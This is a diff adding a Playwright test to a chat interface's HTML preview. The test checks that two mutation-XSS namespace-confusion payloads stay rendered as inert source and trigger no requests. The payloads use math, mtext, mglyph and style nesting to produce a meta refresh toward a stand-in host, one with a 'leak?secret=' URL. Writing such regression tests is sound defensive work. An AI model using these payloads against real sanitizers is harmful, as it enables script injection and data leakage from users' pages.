@@ -113,3 +113,31 @@ test("hostile HTML cannot reach Halv, open a window or send requests", async ({ 
   await expect(page).toHaveURL(/ux-audit\.html\?state=chat-active/);
   await expect(page.getByRole("button", { name: "Visual", exact: true })).toBeVisible();
 });
+
+// Namespace confusion: the sanitized markup parses into a live meta refresh.
+const mutations = [
+  `<math><mtext><table><mglyph><style><meta http-equiv=refresh content="0;url=https://blocked.invalid/leak?secret=42">`,
+  `<form><math><mtext></form><form><mglyph><style></math><meta http-equiv=refresh content="0;url=https://blocked.invalid/c">`,
+];
+
+test("markup that changes when the preview parses it stays as source", async ({ page }) => {
+  const requests: string[] = [];
+  await page.context().route("https://blocked.invalid/**", async (route) => {
+    requests.push(route.request().url());
+    await route.abort();
+  });
+  await openReply(page, preview);
+  const results = await page.evaluate(async (vectors) => {
+    const { staticMarkup } = await import("/src/visualReply.ts") as typeof import("../../src/visualReply.ts");
+    return vectors.map((html) => staticMarkup(html));
+  }, mutations);
+  expect(results).toEqual([null, null]);
+  for (const html of mutations) {
+    await openReply(page, html);
+    await expect(page.locator(".markdown-body iframe")).toHaveCount(0);
+    await expect(page.getByRole("group", { name: "HTML preview" })).toHaveCount(0);
+    await expect(page.locator(".markdown-body code").filter({ hasText: "blocked.invalid" })).toBeVisible();
+  }
+  expect(requests).toEqual([]);
+  await expect(page).toHaveURL(/ux-audit\.html\?state=chat-active/);
+});
